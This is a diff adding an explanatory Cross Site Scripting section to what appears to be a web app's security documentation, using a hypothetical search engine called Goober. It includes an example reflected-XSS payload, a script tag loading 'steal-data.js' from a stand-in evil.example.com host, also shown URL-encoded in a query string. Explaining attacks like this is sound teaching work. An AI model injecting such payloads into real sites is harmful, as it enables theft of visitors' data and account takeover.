@@ -267,6 +267,39 @@ app.disable('x-powered-by')
 
 ## Cross Site Scripting
 
+Cross-site Scripting (XSS) is a client-side code injection attack. The attacker aims to execute malicious scripts in a web browser of the victim by including malicious code in a legitimate web page or web application.
+
+### XSS vulnerabilities
+
+An XSS vulnerability arises when web applications take data from users and dynamically include it in web pages without first properly validating the data. XSS vulnerabilities allow an attacker to execute arbitrary commands and display arbitrary content in a victim user's browser. A successful XSS attack leads to an attacker controlling the victim’s browser or account on the vulnerable web application. 
+
+**Scenario #1**: For example, let’s say you run a search engine called Goober. Every time you do a search, it displays your search terms right above your results. For example, let’s say we’ve searched for “javascript jokes”. When you do a search, your search terms also appear in your query string. The full URL might look something like this:
+
+`https://goober.example.com/search?query=javascript+jokes`
+
+The search results might look like the screenshot below. Notice how the text appears right on the page:
+
+<h1 align="center">
+    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-ok.png" alt="xss" /></a>
+</h1>
+
+What if we could search for something like `<script src="http://evil.example.com/steal-data.js"></script>`? That URL would look like this:
+
+`https://goober.example.com/search?query=<script%20src="http://evil.example.com/steal-data.js"></script>`
+
+And here’s how it would appear on your page:
+
+<h1 align="center">
+    <a><img width="533" height="310" src="https://github.com/danny00747/mean-stack-web-app/blob/master/wiki/images/xss-filter-malicious.png" alt="xss" /></a>
+</h1>
+
+Suddenly, a malicious JavaScript file was executed just because you visited a URL! That’s not good.
+
+
+
+
+
+
 ## Strict Transport Security
 
 ## X Frame Options
